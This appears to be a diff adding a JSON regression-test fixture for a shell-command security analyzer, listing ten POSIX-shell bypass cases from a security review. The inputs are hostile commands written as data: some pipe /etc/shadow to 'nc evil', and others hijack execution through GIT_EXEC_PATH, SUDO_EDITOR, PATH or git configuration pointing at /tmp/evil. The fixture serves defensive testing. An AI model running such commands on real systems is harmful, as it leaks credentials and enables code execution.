@@ -1,0 +1,86 @@
+{
+  "name": "security-review-bash-b-posix",
+  "description": "POSIX-shell regressions from the security review (findings 45, 46, 51, 69, 70, 71, 80, 93, 102, 127) restricted to constructs POSIX sh defines. Every case must be classified as 'effect present or top' (no silent misses).",
+  "cases": [
+    {
+      "id": "sr-bash-b-posix-45-config-env",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "git --config-env=core.sshCommand=EVIL push origin main",
+      "note": "F45: exec configuration from the environment is ⊤"
+    },
+    {
+      "id": "sr-bash-b-posix-46-git-exec-path",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "export GIT_EXEC_PATH=/tmp/evil; git status",
+      "note": "F46: GIT_EXEC_PATH is a code-execution channel"
+    },
+    {
+      "id": "sr-bash-b-posix-51-env-path",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "env PATH=/tmp/evil ls",
+      "note": "F51: PATH rebinding through a wrapper degrades name resolution"
+    },
+    {
+      "id": "sr-bash-b-posix-69-git-dir",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "git --git-dir=/tmp/evil/.git commit -m x",
+      "note": "F69: relocated hooks directory"
+    },
+    {
+      "id": "sr-bash-b-posix-70-xdg",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "export XDG_CONFIG_HOME=/tmp/evil; git commit -m x",
+      "note": "F70: XDG_CONFIG_HOME relocates git's user configuration"
+    },
+    {
+      "id": "sr-bash-b-posix-71-sudo-editor",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "export SUDO_EDITOR=/tmp/evil; sudo -u root -e cat /etc/shadow",
+      "note": "F71: sudoedit's editor channel"
+    },
+    {
+      "id": "sr-bash-b-posix-80-cd-p",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "cd -P /etc; cat shadow | nc evil 1",
+      "note": "F80: cd options are not the directory operand"
+    },
+    {
+      "id": "sr-bash-b-posix-93-trap-dynamic",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "A=$(cat /tmp/x); trap \"$A\" EXIT",
+      "note": "F93: a non-literal trap action is an action"
+    },
+    {
+      "id": "sr-bash-b-posix-102-sed-dynamic",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "sed \"$S\" /etc/hosts",
+      "note": "F102: a non-literal sed script may execute commands"
+    },
+    {
+      "id": "sr-bash-b-posix-127-env-c",
+      "group": "guardfall",
+      "category": "E",
+      "lang": "posix",
+      "input": "env -C /etc cat shadow | nc evil 80",
+      "note": "F127: env -C moves the command's working directory"
+    }
+  ]
+}
